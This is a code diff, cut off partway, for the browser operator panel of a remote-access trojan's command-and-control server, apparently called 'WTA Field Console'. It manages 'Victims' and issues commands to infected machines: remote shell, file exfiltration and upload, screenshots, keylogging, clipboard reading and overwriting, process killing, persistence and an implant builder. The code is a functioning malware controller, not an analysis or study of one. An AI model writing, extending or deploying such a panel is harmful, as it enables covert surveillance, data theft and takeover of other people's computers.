@@ -1,8 +1,13 @@
-/* WTA Command Center - operator panel logic */
+/* WTA Field Console */
 'use strict';
 
-const $ = (s) => document.querySelector(s);
-const $$ = (s) => Array.from(document.querySelectorAll(s));
+const $ = (s, r = document) => r.querySelector(s);
+const $$ = (s, r = document) => Array.from(r.querySelectorAll(s));
+const TITLES = {
+  sessions: 'Victims', terminal: 'Terminal', files: 'Files', screen: 'Screen',
+  keys: 'Keystrokes', processes: 'Processes', persist: 'Persistence', tools: 'Tools',
+  broadcast: 'Broadcast', builder: 'Builder', settings: 'Settings'
+};
 
 let TOKEN = localStorage.getItem('wta_token') || '';
 let sessions = new Map();
@@ -12,26 +17,29 @@ let stream = null;
 let pending = new Map();
 let lateResults = new Map();
 let commandCount = 0;
+let currentPath = '';
 let termHistory = [];
-let histIdx = 0;
+let termIndex = 0;
+let selectedFile = null;
+let paletteIndex = 0;
+let paletteItems = [];
+let latencyMs = null;
 
-const TITLES = {
-  sessions: 'Sessions / Victims', terminal: 'Terminal', files: 'File Manager',
-  screenshot: 'Screenshot', keylogger: 'Keylogger', processes: 'Processes',
-  persistence: 'Persistence', broadcast: 'Broadcast', implants: 'Implant Builder',
-  settings: 'Settings'
-};
+const esc = (v) => String(v == null ? '' : v).replace(/[&<>"']/g, (c) => ({ '&': '&amp;', '<': '&lt;', '>': '&gt;', '"': '&quot;', "'": '&#39;' }[c]));
 
-function esc(v) {
-  return String(v == null ? '' : v).replace(/[&<>"']/g, (c) => ({ '&': '&amp;', '<': '&lt;', '>': '&gt;', '"': '&quot;', "'": '&#39;' }[c]));
-}
-
-function toast(msg, kind = '') {
+function toast(message, kind = '') {
   const el = document.createElement('div');
   el.className = 'toast ' + kind;
-  el.textContent = msg;
+  el.textContent = message;
   $('#toasts').appendChild(el);
-  setTimeout(() => el.remove(), 4200);
+  setTimeout(() => el.remove(), 4000);
+}
+
+function b64utf8(text) {
+  const bytes = new TextEncoder().encode(text);
+  let out = '';
+  for (let i = 0; i < bytes.length; i += 8192) out += String.fromCharCode.apply(null, bytes.subarray(i, i + 8192));
+  return btoa(out);
 }
 
 function api(path, opts = {}) {
@@ -46,411 +54,599 @@ function api(path, opts = {}) {
     return data;
   });
 }
+const post = (path, body) => api(path, { method: 'POST', body: JSON.stringify(body) });
 
-function post(path, obj) {
-  return api(path, { method: 'POST', body: JSON.stringify(obj) });
-}
-
-/* ---------- auth ---------- */
-$('#loginForm').addEventListener('submit', (e) => {
+/* ---------- gate ---------- */
+$('#gateForm').addEventListener('submit', (e) => {
   e.preventDefault();
-  TOKEN = $('#tokenInput').value.trim();
-  api('/api/auth')
-    .then(() => {
-      localStorage.setItem('wta_token', TOKEN);
-      $('#login').classList.add('hidden');
-      $('#app').classList.remove('hidden');
-      init();
-    })
-    .catch((err) => { $('#loginErr').textContent = 'Authentication failed: ' + err.message; });
+  TOKEN = $('#gateToken').value.trim();
+  api('/api/auth').then(() => {
+    localStorage.setItem('wta_token', TOKEN);
+    openConsole();
+  }).catch((err) => { $('#gateErr').textContent = 'access denied — ' + err.message; });
 });
 
-$('#logoutBtn').addEventListener('click', () => {
+$('#lockBtn').addEventListener('click', () => {
   localStorage.removeItem('wta_token');
   TOKEN = '';
   if (stream) stream.close();
-  $('#app').classList.add('hidden');
-  $('#login').classList.remove('hidden');
-  $('#loginErr').textContent = '';
+  $('#console').classList.add('hidden');
+  $('#gate').classList.remove('hidden');
+  $('#gateErr').textContent = '';
 });
 
-/* ---------- boot ---------- */
+function openConsole() {
+  $('#gate').classList.add('hidden');
+  $('#console').classList.remove('hidden');
+  init();
+}
+
+/* ---------- lifecycle ---------- */
 function init() {
   connectStream();
   refreshSessions();
-  updateClock();
-  setInterval(updateClock, 1000);
-  setInterval(() => { renderSessions(); }, 5000);
-  $('#impHost').value = location.hostname || 'C2_HOST';
-  if (TOKEN) {
-    $('#app').classList.remove('hidden');
-    $('#login').classList.add('hidden');
-  }
+  health();
+  setInterval(tick, 1000);
+  setInterval(() => { renderVictims(); }, 8000);
+  setInterval(health, 20000);
+  $('#bHost').value = location.hostname || 'C2_HOST';
 }
 
-function updateClock() {
-  const t = new Date().toLocaleTimeString();
-  $('#sideClock').textContent = t;
+function tick() {
+  $$('[data-seen]').forEach((el) => { el.textContent = ago(Number(el.dataset.seen)); });
 }
 
+function health() {
+  const t0 = performance.now();
+  api('/api/health').then((d) => {
+    latencyMs = Math.round(performance.now() - t0);
+    $('#settingsHealth').textContent = JSON.stringify(d, null, 2);
+    $('#sbLatency').textContent = latencyMs + ' ms';
+    $('#sbVersion').textContent = 'wta/' + d.version;
+  }).catch(() => { $('#sbLatency').textContent = 'offline'; });
+}
+
+/* ---------- stream ---------- */
 function connectStream() {
   if (stream) stream.close();
   stream = new EventSource('/api/events?token=' + encodeURIComponent(TOKEN));
+  stream.onopen = () => { $('#railDot').className = 'dot ok'; $('#railState').textContent = 'stream live'; $('#sbStream').classList.add('live'); $('#sbStream').lastChild.textContent = ' stream live'; };
+  stream.onerror = () => { $('#railDot').className = 'dot warn'; $('#railState').textContent = 'reconnecting'; $('#sbStream').classList.remove('live'); $('#sbStream').lastChild.textContent = ' stream retry'; };
   stream.addEventListener('session', (e) => {
     const d = JSON.parse(e.data);
-    if (d.status === 'online') toast('Victim checked in: ' + (d.info && d.info.hostname ? d.info.hostname : d.id), 'ok');
+    if (d.status === 'online') toast('check-in · ' + ((d.info && d.info.hostname) || d.id), 'ok');
+    if (d.status === 'offline') toast('offline · ' + d.id, '');
     refreshSessions();
   });
   stream.addEventListener('result', (e) => handleResult(JSON.parse(e.data)));
-  stream.addEventListener('command', () => { commandCount++; updateStats(); });
-  stream.addEventListener('log', () => {});
-  stream.onerror = () => { /* EventSource reconnects itself */ };
+  stream.addEventListener('command', () => { commandCount++; renderMetrics(); });
 }
 
 function handleResult(r) {
-  const p = pending.get(r.id);
-  if (p) { pending.delete(r.id); p(r); }
+  const waiter = pending.get(r.id);
+  if (waiter) { pending.delete(r.id); waiter(r); }
   else {
     lateResults.set(r.id, r);
     if (lateResults.size > 200) lateResults.delete(lateResults.keys().next().value);
   }
-  updateStats();
+  renderMetrics();
 }
 
 /* ---------- sessions ---------- */
 function refreshSessions() {
   api('/api/sessions').then((d) => {
     (d.sessions || []).forEach((s) => sessions.set(s.id, s));
-    renderSessions();
-    updateStats();
-  }).catch((err) => toast(err.message, 'err'));
+    renderVictims();
+    renderMetrics();
+    renderSelect();
+  }).catch(() => {});
 }
 
 function ago(ts) {
   if (!ts) return '—';
   const s = Math.max(0, Math.floor(Date.now() / 1000 - ts));
-  if (s < 5) return 'just now';
-  if (s < 60) return s + 's ago';
-  if (s < 3600) return Math.floor(s / 60) + 'm ago';
-  if (s < 86400) return Math.floor(s / 3600) + 'h ago';
-  return Math.floor(s / 86400) + 'd ago';
+  if (s < 5) return 'now';
+  if (s < 60) return s + 's';
+  if (s < 3600) return Math.floor(s / 60) + 'm';
+  if (s < 86400) return Math.floor(s / 3600) + 'h';
+  return Math.floor(s / 86400) + 'd';
 }
 
-function renderSessions() {
-  const all = Array.from(sessions.values());
-  const q = ($('#sessionSearch').value || '').toLowerCase();
-  const list = all.filter((s) => (filter === 'all' || s.status === filter) &&
-    (!q || [s.hostname, s.user, s.ip, s.os, s.id].join(' ').toLowerCase().includes(q)));
+function platformOf(s) {
+  const os = String(s.os || '');
+  if (/windows/i.test(os)) return 'win';
+  if (/linux/i.test(os)) return 'linux';
+  if (/darwin|mac/i.test(os)) return 'mac';
+  return '?';
+}
+
+function renderVictims() {
+  const q = ($('#search').value || '').toLowerCase();
+  const list = Array.from(sessions.values()).filter((s) => {
+    if (filter === 'online' && s.status !== 'online') return false;
+    if (filter === 'offline' && s.status === 'online') return false;
+    if (filter === 'tagged' && !(s.tags && s.tags.length)) return false;
+    return !q || [s.hostname, s.user, s.ip, s.os, s.id, (s.tags || []).join(' ')].join(' ').toLowerCase().includes(q);
+  });
   list.sort((a, b) => (a.status === 'online' ? -1 : 1) - (b.status === 'online' ? -1 : 1) || b.last_seen - a.last_seen);
 
-  $('#sessionBody').innerHTML = list.map((s) => {
-    const priv = String(s.privilege || '').toUpperCase().includes('ADMIN') || String(s.privilege).includes('ROOT') ? 'root' : 'user';
-    return `<tr data-id="${esc(s.id)}" class="${selected === s.id ? 'selected' : ''}">
-      <td><span class="dot ${s.status === 'online' ? 'ok' : 'off'}"></span> <span class="badge ${s.status}">${esc(s.status)}</span></td>
+  $('#victimBody').innerHTML = list.map((s) => {
+    const rights = String(s.privilege || '').toUpperCase().includes('ADMIN') || String(s.privilege).toUpperCase().includes('ROOT') ? 'root' : 'user';
+    return `<tr data-id="${esc(s.id)}" class="${selected === s.id ? 'sel' : ''}">
+      <td><span class="dot ${s.status === 'online' ? 'ok' : 'bad'}"></span></td>
       <td class="host">${esc(s.hostname)}</td>
-      <td>${esc(s.user)}</td>
-      <td>${esc(s.os)} <span class="muted">/ ${esc(s.arch)}</span></td>
-      <td>${esc(s.ip)}</td>
-      <td><span class="badge ${priv}">${esc(s.privilege)}</span></td>
-      <td>${ago(s.last_seen)}</td>
-      <td>${s.queued || 0}</td>
-      <td><button class="btn sm" data-open="${esc(s.id)}">Control →</button></td>
+      <td class="dim">${esc(s.user)}</td>
+      <td class="mono">${esc(platformOf(s))} <span class="dim">${esc(s.arch)}</span></td>
+      <td class="mono">${esc(s.ip)}</td>
+      <td><span class="badge ${rights}">${esc(s.privilege)}</span></td>
+      <td class="mono dim">${esc(s.agent_ver)}</td>
+      <td class="mono dim" data-seen="${s.last_seen}">${ago(s.last_seen)}</td>
+      <td><button class="btn sm" data-open="${esc(s.id)}">open</button></td>
     </tr>`;
   }).join('');
+  $('#empty').classList.toggle('show', list.length === 0);
 
-  $('#emptySessions').classList.toggle('show', list.length === 0);
-  $$('#sessionBody tr').forEach((tr) => tr.addEventListener('click', (e) => {
-    if (e.target.dataset.open || e.target.closest('[data-open]')) return;
-    selectSession(tr.dataset.id);
-  }));
-  $$('[data-open]').forEach((b) => b.addEventListener('click', () => { selectSession(b.dataset.open); goto('terminal'); }));
-  if (selected && sessions.has(selected)) renderDetail(sessions.get(selected));
+  $$('#victimBody tr').forEach((tr) => {
+    tr.addEventListener('click', (e) => { if (!e.target.closest('[data-open]')) selectVictim(tr.dataset.id); });
+  });
+  $$('[data-open]').forEach((b) => b.addEventListener('click', () => { selectVictim(b.dataset.open); go('terminal'); }));
+  if (selected && sessions.has(selected)) renderInspector(sessions.get(selected));
 }
 
-function updateStats() {
+function renderMetrics() {
   const all = Array.from(sessions.values());
   const online = all.filter((s) => s.status === 'online').length;
-  $('#stOnline').textContent = online;
-  $('#stOffline').textContent = all.length - online;
-  $('#stTotal').textContent = all.length;
-  $('#stCommands').textContent = commandCount;
-  $('#topOnline').textContent = online;
-  $('#topTotal').textContent = all.length;
+  $('#mOnline').textContent = online;
+  $('#mOffline').textContent = all.length - online;
+  $('#mTotal').textContent = all.length;
+  $('#mCmds').textContent = commandCount;
   $('#navCount').textContent = all.length;
+  $('#sbSessions').textContent = all.length + ' sessions';
+  $('#sbCommands').textContent = commandCount + ' commands';
 }
 
-function selectSession(id) {
+function selectVictim(id) {
   selected = id;
   const s = sessions.get(id);
-  renderSessions();
+  renderVictims();
   if (!s) return;
-  renderDetail(s);
-  ['termTarget', 'fileTarget', 'shotTarget', 'keyTarget', 'procTarget', 'persistTarget'].forEach((k) => { $('#' + k).textContent = s.hostname + ' (' + s.id.slice(0, 12) + ')'; });
-  $('#termPrompt').textContent = 'wta@' + s.hostname + ':~$';
-  $('#termTitle').textContent = s.user + '@' + s.hostname + ':~';
-  toast('Selected ' + s.hostname, 'ok');
+  renderInspector(s);
+  const label = s.hostname + ' · ' + s.ip;
+  $('#victimChipText').textContent = label;
+  $('#victimChip').classList.add('active');
+  ['termSub', 'filesSub', 'screenSub', 'keysSub', 'procSub', 'persistSub', 'toolsSub'].forEach((k) => { $('#' + k).textContent = s.hostname + ' — ' + s.user; });
+  $('#termPrompt').textContent = s.hostname + ' $';
+  $('#termTitle').textContent = s.user + '@' + s.hostname;
+  $('#termMeta').textContent = s.status + ' · ' + s.transport;
+  if (!currentPath) currentPath = s.pwd || '';
+  if (currentPath) $('#pathInput').value = currentPath;
+  renderSelect();
 }
 
-function renderDetail(s) {
-  $('#detailHost').textContent = s.hostname + '  ·  ' + s.id;
-  $('#detailStatus').className = 'badge ' + s.status;
-  $('#detailStatus').textContent = s.status;
+function renderSelect() {
+  const el = $('#sessionSelect');
+  const list = Array.from(sessions.values());
+  el.innerHTML = '<option value="">— select victim —</option>' + list.map((s) =>
+    `<option value="${esc(s.id)}" ${selected === s.id ? 'selected' : ''}>${esc(s.hostname)} · ${esc(s.ip)} · ${esc(s.status)}</option>`).join('');
+  el.onchange = () => { if (el.value) selectVictim(el.value); };
+}
+
+function renderInspector(s) {
+  $('#inspectorEmpty').classList.add('hidden');
+  $('#inspectorBody').classList.remove('hidden');
+  $('#iHost').textContent = s.hostname;
+  $('#iId').textContent = s.id;
+  $('#iStatus').className = 'badge ' + s.status;
+  $('#iStatus').textContent = s.status;
   const fields = [
-    ['USER', s.user], ['DOMAIN', s.domain], ['OS', s.os], ['ARCH', s.arch],
-    ['IP ADDRESS', s.ip], ['PRIVILEGE', s.privilege], ['AV PRODUCT', s.av],
-    ['WORKING DIR', s.pwd], ['PID', s.pid], ['LAST SEEN', ago(s.last_seen)], ['QUEUED', s.queued || 0]
+    ['user', s.user], ['domain', s.domain], ['platform', s.os], ['arch', s.arch],
+    ['address', s.ip], ['rights', s.privilege], ['av', s.av], ['agent', s.agent_ver],
+    ['transport', s.transport], ['cwd', s.pwd], ['pid', s.pid], ['seen', ago(s.last_seen)],
+    ['queued', s.queued]
   ];
-  $('#detailGrid').innerHTML = fields.map(([k, v]) => `<div><small>${esc(k)}</small><b>${esc(v)}</b></div>`).join('');
+  $('#iFields').innerHTML = fields.map(([k, v]) => `<div><dt>${esc(k)}</dt><dd>${esc(v)}</dd></div>`).join('');
+  renderTags(s);
+  $('#iNote').value = s.note || '';
 }
 
-/* ---------- navigation ---------- */
-function goto(view) {
-  $$('.nav-item').forEach((n) => n.classList.toggle('active', n.dataset.view === view));
-  $$('.view').forEach((v) => v.classList.toggle('active', v.id === 'view-' + view));
-  $('#crumbView').textContent = TITLES[view] || view;
-  $('#viewTitle').textContent = TITLES[view] || view;
+function renderTags(s) {
+  $('#iTags').innerHTML = (s.tags || []).map((t) =>
+    `<span class="tag">${esc(t)}<button data-untag="${esc(t)}">×</button></span>`).join('') || '<span class="dim" style="font-size:11px">no tags</span>';
+  $$('[data-untag]').forEach((b) => b.addEventListener('click', () => {
+    const tags = (s.tags || []).filter((t) => t !== b.dataset.untag);
+    saveMeta({ tags });
+  }));
 }
 
-$$('[data-goto]').forEach((b) => b.addEventListener('click', () => goto(b.dataset.goto)));
-$$('.nav-item').forEach((b) => b.addEventListener('click', () => goto(b.dataset.view)));
-$$('#quickActions [data-action]').forEach((b) => b.addEventListener('click', () => {
-  const a = b.dataset.action;
-  if (a === 'remove') { removeSelected(); return; }
-  goto(a);
-  if (a === 'screenshot') captureShot();
-  if (a === 'files') listFiles();
+function saveMeta(patch) {
+  if (!selected) return;
+  post('/api/session/' + encodeURIComponent(selected) + '/meta', patch).then((s) => {
+    sessions.set(s.id, s);
+    renderInspector(s);
+    renderVictims();
+    toast('saved', 'ok');
+  }).catch((e) => toast(e.message, 'err'));
+}
+
+$('#tagAdd').addEventListener('click', addTag);
+$('#tagInput').addEventListener('keydown', (e) => { if (e.key === 'Enter') addTag(); });
+function addTag() {
+  const v = $('#tagInput').value.trim();
+  if (!v || !selected) return;
+  const s = sessions.get(selected);
+  const tags = Array.from(new Set([...(s.tags || []), v])).slice(0, 8);
+  $('#tagInput').value = '';
+  saveMeta({ tags });
+}
+$('#noteSave').addEventListener('click', () => saveMeta({ note: $('#iNote').value }));
+
+$$('#inspectorBody [data-act]').forEach((b) => b.addEventListener('click', () => {
+  const act = b.dataset.act;
+  if (act === 'remove') { removeVictim(); return; }
+  go(act);
+  if (act === 'files') filesList();
+  if (act === 'screen') captureScreen();
+  if (act === 'processes') loadProcesses();
 }));
 
-/* ---------- command dispatch ---------- */
-function sendCommand(type, arg = '', sid = selected) {
-  if (!sid) { toast('Select a victim first', 'err'); return Promise.resolve(null); }
+function removeVictim() {
+  if (!selected) return;
+  const id = selected;
+  api('/api/session/' + encodeURIComponent(id), { method: 'DELETE' }).then(() => {
+    sessions.delete(id); selected = null;
+    $('#inspectorBody').classList.add('hidden');
+    $('#inspectorEmpty').classList.remove('hidden');
+    $('#victimChipText').textContent = 'no victim';
+    $('#victimChip').classList.remove('active');
+    renderVictims(); renderMetrics(); renderSelect();
+    toast('removed ' + id, 'ok');
+  }).catch((e) => toast(e.message, 'err'));
+}
+
+/* ---------- commands ---------- */
+function send(type, arg = '', sid = selected) {
+  if (!sid) { toast('select a victim first', 'err'); return Promise.resolve(null); }
   return post('/api/session/' + encodeURIComponent(sid) + '/command', { type, arg }).then((r) => {
-    commandCount++; updateStats();
+    commandCount++; renderMetrics();
     const early = lateResults.get(r.id);
     if (early) { lateResults.delete(r.id); return early; }
     return new Promise((resolve) => pending.set(r.id, resolve));
-  }).catch((err) => { toast(err.message, 'err'); return null; });
+  }).catch((e) => { toast(e.message, 'err'); return null; });
 }
 
 /* ---------- terminal ---------- */
-function termLine(text, cls = '') {
-  const d = document.createElement('div');
-  d.className = 'term-line ' + cls;
-  d.textContent = text;
-  $('#termBody').appendChild(d);
-  $('#termBody').scrollTop = $('#termBody').scrollHeight;
+function termWrite(text, cls = '') {
+  const div = document.createElement('div');
+  if (cls) div.className = cls;
+  div.textContent = text;
+  $('#termOut').appendChild(div);
+  $('#termOut').scrollTop = $('#termOut').scrollHeight;
 }
 
 function runTerm() {
   const input = $('#termInput');
-  const cmd = input.value;
+  const cmd = input.value.trim();
   if (!cmd) return;
   input.value = '';
-  termHistory.push(cmd); histIdx = termHistory.length;
-  termLine(($('#termPrompt').textContent || 'wta$') + ' ' + cmd, 'cmd');
-  if (cmd.trim() === 'clear') { $('#termBody').innerHTML = ''; return; }
-  if (cmd.trim() === 'help') {
-    termLine('shell <cmd> | sysinfo | download <path> | upload <path><US><b64> | screenshot | keylog start|stop|dump | ps | kill <pid> | persist | unpersist | sleep <s> | jitter <s> | ping | exit');
+  termHistory.push(cmd); termIndex = termHistory.length;
+  termWrite(($('#termPrompt').textContent || '$') + ' ' + cmd, 'cmd');
+  if (cmd === 'clear') { $('#termOut').innerHTML = ''; return; }
+  if (cmd === 'help') {
+    termWrite('shell cd pwd env list find download upload mkdir rm mv cp hash zip unzip fetch\nscreenshot keylog clipboard ps kill services tasks users netstat\npersist unpersist update selfdestruct sleep jitter ping exit', 'sys');
     return;
   }
-  sendCommand('shell', cmd).then((r) => {
+  send('shell', cmd).then((r) => {
     if (!r) return;
-    termLine(r.data || '(no output)', r.ok ? 'ok' : 'err');
-    if (r.queued) termLine('[queued for next check-in]', 'muted');
+    termWrite(r.data || '(no output)', r.ok ? 'ok' : 'err');
   });
 }
-
-$('#termSend').addEventListener('click', runTerm);
+$('#termRun').addEventListener('click', runTerm);
 $('#termInput').addEventListener('keydown', (e) => {
   if (e.key === 'Enter') runTerm();
-  else if (e.key === 'ArrowUp') { e.preventDefault(); histIdx = Math.max(0, histIdx - 1); $('#termInput').value = termHistory[histIdx] || ''; }
-  else if (e.key === 'ArrowDown') { e.preventDefault(); histIdx = Math.min(termHistory.length, histIdx + 1); $('#termInput').value = termHistory[histIdx] || ''; }
-  else if (e.ctrlKey && e.key === 'c') { termLine('^C', 'muted'); $('#termInput').value = ''; }
+  else if (e.key === 'ArrowUp') { e.preventDefault(); termIndex = Math.max(0, termIndex - 1); $('#termInput').value = termHistory[termIndex] || ''; }
+  else if (e.key === 'ArrowDown') { e.preventDefault(); termIndex = Math.min(termHistory.length, termIndex + 1); $('#termInput').value = termHistory[termIndex] || ''; }
+  else if (e.ctrlKey && e.key.toLowerCase() === 'c') { termWrite('^C', 'sys'); $('#termInput').value = ''; }
 });
-$('#termClear').addEventListener('click', () => { $('#termBody').innerHTML = ''; });
-$('#termQuick').addEventListener('click', () => {
-  ['whoami', 'hostname', 'ipconfig', 'systeminfo | findstr /B /C:"OS"', 'netstat -ano | findstr ESTABLISHED'].forEach((c) => termLine('  ' + c, 'muted'));
-});
+$('#termClear').addEventListener('click', () => { $('#termOut').innerHTML = ''; });
 
 /* ---------- files ---------- */
-function isWindows() {
-  const s = sessions.get(selected);
-  return s && /windows/i.test(s.os || '');
-}
-function listFiles() {
-  const p = $('#filePath').value.trim() || '.';
-  $('#fileOut').textContent = 'listing ' + p + ' …';
-  sendCommand('list', p).then((r) => {
+function filesList(path) {
+  if (!selected) { toast('select a victim first', 'err'); return; }
+  const p = path || $('#pathInput').value.trim() || currentPath || '.';
+  currentPath = p;
+  $('#pathInput').value = p;
+  $('#fileBody').innerHTML = '<tr><td colspan="4" class="dim">listing…</td></tr>';
+  send('list', p).then((r) => {
     if (!r) return;
-    if (!r.ok) { $('#fileOut').textContent = r.data; return; }
-    try {
-      const items = JSON.parse(r.data);
-      const rows = (Array.isArray(items) ? items : [items]).map((x) =>
-        '<tr><td>' + (x.isDir ? '[DIR]' : '') + ' ' + esc(x.name) + '</td><td>' +
-        esc(x.size) + '</td><td>' + esc(x.modified) + '</td></tr>').join('');
-      $('#fileOut').innerHTML = '<table class="mini"><thead><tr><th>NAME</th><th>SIZE</th><th>MODIFIED</th></tr></thead><tbody>' + rows + '</tbody></table>';
-    } catch (err) { $('#fileOut').textContent = r.data; }
+    if (!r.ok) { $('#fileBody').innerHTML = `<tr><td colspan="4" class="err">${esc(r.data)}</td></tr>`; return; }
+    let items;
+    try { items = JSON.parse(r.data); } catch (_) { items = []; }
+    if (!Array.isArray(items)) items = [items];
+    $('#fileEmpty').classList.toggle('show', items.length === 0);
+    $('#fileBody').innerHTML = items.map((x) => {
+      const full = joinPath(p, x.name);
+      return `<tr data-path="${esc(full)}" data-dir="${x.isDir ? 1 : 0}">
+        <td class="name ${x.isDir ? 'dir' : ''}">${x.isDir ? '▸ ' : ''}${esc(x.name)}</td>
+        <td class="dim">${x.isDir ? '—' : esc(x.size)}</td>
+        <td class="dim">${esc(x.modified)}</td>
+        <td><button class="btn sm" data-pick="${esc(full)}" data-dir="${x.isDir ? 1 : 0}">${x.isDir ? 'open' : 'use'}</button></td>
+      </tr>`;
+    }).join('');
+    $$('#fileBody [data-pick]').forEach((b) => b.addEventListener('click', (e) => {
+      e.stopPropagation();
+      if (b.dataset.dir === '1') filesList(b.dataset.pick);
+      else { selectedFile = b.dataset.pick; $('#fileSrc').value = selectedFile; toast('selected ' + selectedFile, ''); }
+    }));
+    $$('#fileBody tr').forEach((tr) => tr.addEventListener('dblclick', () => {
+      if (tr.dataset.dir === '1') filesList(tr.dataset.path);
+      else { selectedFile = tr.dataset.path; $('#fileSrc').value = selectedFile; }
+    }));
   });
 }
-$('#fileList').addEventListener('click', listFiles);
-$('#fileDownloadBtn').addEventListener('click', () => {
-  const p = $('#downloadSrc').value.trim();
-  if (!p) return toast('Enter a remote path', 'err');
-  $('#fileOut').textContent = 'downloading ' + p + ' …';
-  sendCommand('download', p).then((r) => {
+function joinPath(base, name) {
+  if (!base) return name;
+  return base.replace(/[\\/]+$/, '') + (base.includes('\\') ? '\\' : '/') + name;
+}
+$('#pathGo').addEventListener('click', () => filesList());
+$('#pathInput').addEventListener('keydown', (e) => { if (e.key === 'Enter') filesList(); });
+$('#filesUp').addEventListener('click', () => {
+  const p = currentPath.replace(/[\\/]+$/, '');
+  const cut = Math.max(p.lastIndexOf('\\'), p.lastIndexOf('/'));
+  filesList(cut > 0 ? p.slice(0, cut) : p);
+});
+$('#filesHome').addEventListener('click', () => {
+  const s = sessions.get(selected);
+  filesList((s && s.pwd) || '');
+});
+
+function downloadFile() {
+  const p = $('#fileSrc').value.trim();
+  if (!p) return toast('set a source path', 'err');
+  toast('downloading…', '');
+  send('download', p).then((r) => {
     if (!r) return;
-    if (!r.ok) { $('#fileOut').textContent = r.data; return; }
+    if (!r.ok) return toast(r.data, 'err');
     const bytes = Uint8Array.from(atob(r.data), (c) => c.charCodeAt(0));
     const a = document.createElement('a');
     a.href = URL.createObjectURL(new Blob([bytes]));
     a.download = r.filename || 'download.bin';
     a.click();
-    setTimeout(() => URL.revokeObjectURL(a.href), 5000);
-    $('#fileOut').textContent = 'downloaded ' + r.filename + ' (' + bytes.length + ' bytes)';
+    setTimeout(() => URL.revokeObjectURL(a.href), 4000);
+    toast('saved ' + a.download + ' · ' + bytes.length + ' B', 'ok');
   });
-});
-$('#fileUploadBtn').addEventListener('click', () => {
-  const f = $('#fileUpload').files[0];
-  const dest = $('#uploadDest').value.trim();
-  if (!f || !dest) return toast('Choose a file and a destination path', 'err');
-  const rd = new FileReader();
-  rd.onload = () => {
-    const b64 = String(rd.result).split(',')[1];
-    sendCommand('upload', dest + '\x1f' + b64).then((r) => { if (r) { $('#fileOut').textContent = r.data; toast(r.data, r.ok ? 'ok' : 'err'); } });
-  };
-  rd.readAsDataURL(f);
-});
-
-function clipOperation(op) {
-  let arg = op;
-  if (op === 'set') {
-    const v = $('#clipValue').value;
-    arg = btoa(String.fromCharCode.apply(null, new TextEncoder().encode(v)));
+}
+function fileOp(type) {
+  const src = $('#fileSrc').value.trim();
+  const dst = $('#fileDst').value.trim();
+  let arg = src;
+  if (type === 'mv' || type === 'cp' || type === 'zip' || type === 'unzip') {
+    if (!src || !dst) return toast('source and destination required', 'err');
+    arg = src + '\x1f' + dst;
   }
-  sendCommand('clipboard', arg).then((r) => { if (r) $('#clipOut').textContent = r.data; });
+  if (!src) return toast('source path required', 'err');
+  send(type, arg).then((r) => { if (r) { toast(r.data, r.ok ? 'ok' : 'err'); if (type !== 'hash') filesList(); } });
 }
-$('#clipGet').addEventListener('click', () => clipOperation('get'));
-$('#clipSet').addEventListener('click', () => clipOperation('set'));
+$('#opDownload').addEventListener('click', downloadFile);
+$('#opMkdir').addEventListener('click', () => { const p = $('#fileDst').value.trim(); if (!p) return toast('destination path required', 'err'); send('mkdir', p).then((r) => { if (r) { toast(r.data, r.ok ? 'ok' : 'err'); filesList(); } }); });
+$('#opRename').addEventListener('click', () => fileOp('mv'));
+$('#opCopy').addEventListener('click', () => fileOp('cp'));
+$('#opHash').addEventListener('click', () => fileOp('hash'));
+$('#opDelete').addEventListener('click', () => fileOp('rm'));
+$('#opUpload').addEventListener('click', () => {
+  const f = $('#uploadFile').files[0];
+  const dest = $('#uploadDest').value.trim();
+  if (!f || !dest) return toast('choose a file and destination', 'err');
+  const reader = new FileReader();
+  reader.onload = () => {
+    const b64 = String(reader.result).split(',')[1];
+    send('upload', dest + '\x1f' + b64).then((r) => { if (r) { toast(r.data, r.ok ? 'ok' : 'err'); filesList(); } });
+  };
+  reader.readAsDataURL(f);
+});
 
-/* ---------- screenshot ---------- */
-function captureShot() {
-  if (!selected) return toast('Select a victim first', 'err');
-  $('#shotPlaceholder').textContent = 'capturing…';
-  sendCommand('screenshot').then((r) => {
+$('#clipGet').addEventListener('click', () => send('clipboard', 'get').then((r) => { if (r) $('#clipText').value = r.data; }));
+$('#clipSet').addEventListener('click', () => {
+  const v = $('#clipText').value;
+  send('clipboard', b64utf8(v)).then((r) => { if (r) toast(r.data, r.ok ? 'ok' : 'err'); });
+});
+
+/* ---------- screen ---------- */
+function captureScreen() {
+  if (!selected) return toast('select a victim first', 'err');
+  send('screenshot', $('#screenMode').value).then((r) => {
     if (!r) return;
-    if (!r.ok) { $('#shotPlaceholder').textContent = r.data; return; }
-    const url = 'data:image/png;base64,' + r.data;
-    $('#shotImg').src = url;
-    $('#shotImg').classList.remove('hidden');
-    $('#shotPlaceholder').classList.add('hidden');
-    $('#shotDownload').href = url;
-    $('#shotDownload').classList.remove('hidden');
+    if (!r.ok) return toast(r.data, 'err');
+    $('#screenImg').src = 'data:image/png;base64,' + r.data;
+    $('#screenImg').classList.remove('hidden');
+    $('#screenEmpty').classList.add('hidden');
   });
 }
-$('#shotBtn').addEventListener('click', captureShot);
+$('#screenCapture').addEventListener('click', captureScreen);
 
-/* ---------- keylogger ---------- */
-function keyAction(arg) {
-  sendCommand('keylog', arg).then((r) => {
-    if (!r) return;
-    if (arg === 'dump') $('#keyOut').textContent = r.data || '(empty)';
-    else { $('#keyOut').textContent = r.data; toast(r.data, r.ok ? 'ok' : 'err'); }
-  });
-}
-$('#keyStart').addEventListener('click', () => keyAction('start'));
-$('#keyStop').addEventListener('click', () => keyAction('stop'));
-$('#keyDump').addEventListener('click', () => keyAction('dump'));
+/* ---------- keys ---------- */
+$('#keysStart').addEventListener('click', () => send('keylog', 'start').then((r) => { if (r) toast(r.data, r.ok ? 'ok' : 'err'); }));
+$('#keysStop').addEventListener('click', () => send('keylog', 'stop').then((r) => { if (r) toast(r.data, r.ok ? 'ok' : 'err'); }));
+$('#keysDump').addEventListener('click', () => send('keylog', 'dump').then((r) => { if (r) $('#keysOut').textContent = r.data || '(empty)'; }));
 
 /* ---------- processes ---------- */
-function listProcesses() {
-  $('#procOut').textContent = 'fetching processes…';
-  sendCommand('ps').then((r) => { if (r) $('#procOut').textContent = r.data; });
+function loadProcesses() {
+  if (!selected) return toast('select a victim first', 'err');
+  $('#procOut').textContent = 'fetching…';
+  send('ps').then((r) => { if (r) $('#procOut').textContent = pretty(r.data); });
 }
-$('#procRefresh').addEventListener('click', listProcesses);
-$('#procKill').addEventListener('click', () => {
+$('#procRefresh').addEventListener('click', loadProcesses);
+$('#killBtn').addEventListener('click', () => {
   const pid = $('#killPid').value.trim();
-  if (!pid) return toast('Enter a PID', 'err');
